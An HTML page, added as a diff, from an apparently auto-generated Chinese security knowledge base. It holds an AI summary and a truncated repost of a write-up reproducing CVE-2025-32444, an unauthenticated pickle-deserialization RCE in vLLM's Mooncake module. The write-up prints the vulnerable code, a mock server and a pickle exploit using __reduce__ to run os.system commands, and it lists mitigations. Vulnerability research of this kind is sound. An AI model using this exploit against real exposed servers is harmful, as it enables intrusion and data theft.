@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2025-32444：Mooncake模块无授权RCE漏洞验证 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2025-32444：Mooncake模块无授权RCE漏洞验证</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-08
+ · 作者：野指针 · <a href="https://xz.aliyun.com/news/91065" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">- 攻击事件背景：CVE-2025-32444是开源大模型推理框架vLLM（≤0.8.4）中Mooncake KV传输模块（vllm/backend/kv/mooncake_kv.py）存在的无授权远程代码执行（RCE）漏洞，CVSS评分9.8（高危）。Mooncake是面向LLM推理的KV Cache传输引擎，用于vLLM分布式推理场景下的KV缓存跨节点传输。该漏洞使任何能访问目标5555端口的攻击者无需任何身份验证即可在服务器上执行任意代码，直接威胁AI推理基础设施的机密性、完整性与可用性，属于针对AI系统基础设施的攻击。
+- 时间线：漏洞影响vLLM ≤0.8.4版本；vLLM 0.8.5通过将绑定地址改为127.0.0.1并将pickle替换为msgpack完成官方修复；2026-01-08本文发布，在授权环境下完成漏洞的源代码级分析与复现验证。
+- 攻击原理：漏洞由网络层与代码层双重缺陷叠加形成。其一为无认证端口暴露：MooncakeKVPipe默认通过ZMQ REP套接字绑定tcp://0.0.0.0:5555，监听所有网卡且无任何身份验证或权限校验机制；其二为不安全反序列化：handle_request()直接对网络接收的原始数据执行pickle.loads()，而pickle反序列化过程可执行任意代码，攻击者只需构造含恶意__reduce__方法（返回(os.system, (cmd,))）的对象，服务端反序列化时即触发任意命令执行。
+- 攻击详情：完整攻击链为：构造恶意pickle对象→序列化生成Payload→经ZMQ REQ套接字发送至目标5555端口→服务端pickle.loads()反序列化触发os.system执行命令→实现无授权RCE。文章在Kali Linux 2025（Python虚拟环境+pyzmq 25.1.2）下复现：编写复刻漏洞逻辑的模拟服务vllm_vuln_mock.py、用exp_mock.py生成通过__reduce__执行echo/uname/whoami并写入/tmp/CVE_RCE_SUCCESS.txt的恶意Payload、用attack_mock.py发送攻击并验证命令执行成功。攻击效果包括：vLLM以root权限运行时攻击者直接获得最高权限、内核版本/主机名等系统信息泄露、任意文件读写与敏感数据窃取、后门植入，以及以该服务器为跳板对内网其他主机进行横向渗透。
+- 攻击特征：（1）攻击面特征：TCP 5555端口、ZMQ REP/REQ通信模式、绑定0.0.0.0；（2）Payload特征：pickle序列化数据内嵌__reduce__方法与os.system调用，属典型Python反序列化RCE利用模式；（3）攻击门槛低：无需凭证、无需交互、单包即可触发，攻击复杂度低（CVSS 9.8）；（4）影响面大：vLLM广泛部署于大模型推理服务，暴露公网的服务器面临模型资产窃取、数据泄露与算力劫持风险；（5）防御特征：官方修复采用绑定127.0.0.1切断远程访问链路+msgpack安全序列化彻底消除代码执行能力（可选启用CurveZMQ认证强化访问控制），临时防护可通过iptables限制5555端口来源、改用IPC socket、非root用户运行服务，并排查替换全部pickle使用场景实现。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-20T01:09:00</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">一、漏洞核心信息
+CVE编号
+CVE-2025-32444
+影响组件
+vLLM ≤0.8.4，Mooncake KV传输模块（mooncake_kv.py）
+漏洞类型
+无授权远程代码执行（RCE）
+CVSS评分
+9.8（高危）
+触发条件
+目标5555端口可访问，vLLM启用Mooncake KV模块
+复现环境
+Kali Linux 2025（6.11.2-amd64）、Python虚拟环境（vuln-env）
+二、漏洞根源：vLLM源代码缺陷分析
+2.1 网络层缺陷：无认证端口暴露
+vLLM Mooncake模块默认绑定所有网卡的5555端口，无任何认证机制，核心代码位于vllm/backend/kv/mooncake_kv.py：
+class MooncakeKVPipe:
+    def __init__(self, addr: str = &#34;tcp://0.0.0.0:5555&#34;):
+        self.context = zmq.Context()
+        self.socket = self.context.socket(zmq.REP)
+        self.socket.bind(addr)  # 无认证绑定所有网卡
+        self.poller = zmq.Poller()
+        self.poller.register(self.socket, zmq.POLLIN)
+缺陷：任意攻击者可通过网络访问5555端口，无需身份验证或权限校验。
+​
+2.2 代码层缺陷：不安全反序列化
+模块使用pickle处理输入数据，pickle支持反序列化时执行代码，且无任何输入校验：
+def handle_request(self):
+    try:
+        data = self.socket.recv()
+        request = pickle.loads(data)  # 直接反序列化外部数据
+        response = self._process_request(request)
+        self.socket.send(pickle.dumps(response))
+    except Exception as e:
+        self.socket.send(pickle.dumps({&#34;error&#34;: str(e)}))
+缺陷：攻击者构造恶意pickle数据，即可通过__reduce__方法触发任意命令执行。
+​
+2.3 漏洞触发链路
+1. 攻击者构造含恶意__reduce__方法的对象，通过pickle序列化生成malicious_payload.pkl
+2. 向目标5555端口发送恶意Payload
+3. 目标执行pickle.loads()反序列化，触发恶意代码
+4. 实现无授权RCE，获取服务器控制权
+三、漏洞复现
+3.1 复现环境准备
+# 1. 创建工作目录并进入
+mkdir -p ~/cve-2025-32444 &amp;&amp; cd ~/cve-2025-32444
+
+# 2. 建立并激活虚拟环境
+python3 -m venv vuln-env
+source vuln-env/bin/activate
+
+# 3. 安装核心依赖（适配漏洞环境）
+pip install pyzmq==25.1.2 msgpack -i https://pypi.tuna.tsinghua.edu.cn/simple
+3.2 核心文件编写
+3.2.1 漏洞服务模拟脚本（vllm_vuln_mock.py）
+复刻vLLM 0.8.4 Mooncake模块核心漏洞逻辑：
+import pickle
+import zmq
+import threading
+import time
+import sys
+
+class MooncakeKVPipeVuln:
+    def __init__(self):
+        self.context = zmq.Context()
+        self.socket = self.context.socket(zmq.REP)
+        self.socket.setsockopt(zmq.RCVTIMEO, 5000)
+        self.socket.setsockopt(zmq.LINGER, 0)
+        self.socket.bind(&#34;tcp://0.0.0.0:5555&#34;)  # 漏洞点1：无认证监听
+        print(&#34;漏洞服务启动成功：监听 0.0.0.0:5555&#34;, file=sys.stdout)
+
+    def receive_data(self):
+        while True:
+            try:
+                data = self.socket.recv()
+                result = pickle.loads(data)  # 漏洞点2：不安全反序列化
+                self.socket.send(b&#34;Exploit Success&#34;)
+                print(f&#34;接收数据并执行：{result}&#34;, file=sys.stdout)
+            except zmq.Again:
+                continue
+            except Exception as e:
+                print(f&#34;处理数据失败：{str(e)}&#34;, file=sys.stderr)
+                break
+
+if __name__ == &#34;__main__&#34;:
+    vuln_server = MooncakeKVPipeVuln()
+    t = threading.Thread(target=vuln_server.receive_data)
+    t.daemon = True
+    t.start()
+    while True:
+        time.sleep(1)
+3.2.2 恶意Payload生成脚本（exp_mock.py）
+生成含恶意命令的pickle序列化文件malicious_payload.pkl：
+import pickle
+import os
+
+class CVE_2025_32444_Exploit:
+    def __reduce__(self):
+        # 构造攻击命令：写入标识文件+泄露系统信息
+        cmd = &#34;echo &#39;CVE-2025-32444 漏洞复现成功!!!&#39; &gt; /tmp/CVE_RCE_SUCCESS.txt &amp;&amp; uname -a &gt;&gt; /tmp/CVE_RCE_SUCCESS.txt &amp;&amp; whoami &gt;&gt; /tmp/CVE_RCE_SUCCESS.txt&#34;
+        return (os.system, (cmd,))
+
+# 生
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
